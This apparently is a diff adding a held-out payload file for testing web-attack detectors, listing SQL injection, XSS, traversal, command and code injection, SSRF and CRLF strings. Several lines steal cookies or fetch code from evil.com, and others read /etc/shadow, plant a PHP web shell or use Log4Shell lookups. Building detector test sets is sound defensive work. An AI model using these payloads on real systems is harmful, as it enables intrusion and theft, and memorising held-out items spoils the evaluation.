@@ -1,0 +1,69 @@
+# Held-out attack payloads, written after the detectors were tuned and evaluated once
+# without further tuning. Results are reported as measured. Format: category<TAB>payload
+sqli	' oR 2>1 -- x
+sqli	1' aNd 3 between 1 and 5--
+sqli	' or 'abc' like 'a%
+sqli	" || "1"="1
+sqli	1) AND 7781=7781 AND (3415=3415
+sqli	1' AND 5151=5151 AND 'hPbN'='hPbN
+sqli	1 AND 3216=(SELECT 3216 FROM PG_SLEEP(5))
+sqli	1';SELECT SLEEP(5)#
+sqli	-5305' UNION ALL SELECT CONCAT(0x71,0x7a),NULL-- -
+sqli	1 OR ELT(1=1,SLEEP(3))
+sqli	' OR 1 IN (SELECT @@version)--
+sqli	1 AND (SELECT * FROM (SELECT(SLEEP(2)))x)
+sqli	admin' or '1'='1'/*
+sqli	1'||(SELECT CHR(65)||CHR(66) FROM DUAL)||'
+sqli	1 procedure analyse(extractvalue(rand(),concat(0x3a,version())),1)
+sqli	1' and (select substring(@@version,1,1))='5
+sqli	1;update users set role='admin' where id=1
+sqli	' UNION/**/SELECT/**/password/**/FROM/**/users#
+sqli	1%20union%20select%20null--
+sqli	x' OR SUBSTR(user,1,1)='a
+xss	<svg><animate onbegin=alert(1) attributeName=x dur=1s>
+xss	<iframe srcdoc="<script>alert(1)</script>">
+xss	<form action="javascript:alert(1)"><input type=submit>
+xss	<button formaction=javascript:alert(1)>x</button>
+xss	<audio src=x onerror=alert(1)>
+xss	<x onclick=alert(1)>click
+xss	"><img src=1 onerror=confirm(document.domain)>
+xss	</title><script>alert(1)</script>
+xss	<svg><script>alert&#40;1&#41;</script>
+xss	<a href="&#106;avascript:alert(1)">x</a>
+xss	<img src="x" onerror="&#97;lert(1)">
+xss	';document.location='http://evil.com/?c='+document.cookie;//
+xss	<script>fetch('//evil.com?c='+document.cookie)</script>
+xss	<object data=javascript:alert(1)>
+xss	<isindex type=image src=1 onerror=alert(1)>
+xss	<img src=x:alert(alt) onerror=eval(src) alt=0>
+traversal	..././..././..././etc/passwd
+traversal	..%c0%af..%c0%afetc/passwd
+traversal	/var/www/../../etc/shadow
+traversal	....\\....\\....\\windows\\system32\\drivers\\etc\\hosts
+traversal	php://filter/read=string.rot13/resource=config.php
+traversal	%2e%2e/%2e%2e/%2e%2e/proc/self/cmdline
+traversal	file:///c:/windows/win.ini
+command	| id
+command	; uname -a
+command	&& cat /etc/shadow
+command	|| ping -c 3 evil.com
+command	$(curl http://evil.com/x)
+command	`wget http://evil.com/s.sh`
+command	;nslookup evil.com;
+command	a;python -c 'import os;os.system("id")'
+command	x; perl -e 'print 1'
+command	%0Awhoami
+code	<?php echo shell_exec($_GET['x']); ?>
+code	passthru('ls');
+code	${jndi:dns://evil.com/x}
+code	${${env:BARFOO:-j}ndi${env:BARFOO:-:}${env:BARFOO:-l}dap${env:BARFOO:-:}//evil.com/a}
+code	{{config.items()}}
+code	<%= 7*7 %><%= system('id') %>
+code	C:11:"ArrayObject":37:{x:i:0;a:0:{};m:a:0:{}}
+code	<!DOCTYPE x [ <!ENTITY y SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd"> ]>
+ssrf	http://169.254.169.254.nip.io/
+ssrf	gopher://localhost:25/_HELO
+ssrf	http://0177.0.0.1/
+ssrf	http://[::ffff:169.254.169.254]/
+crlf	%0d%0aContent-Length:%200%0d%0a%0d%0aHTTP/1.1%20200%20OK
+crlf	test%0aSet-Cookie:admin=true
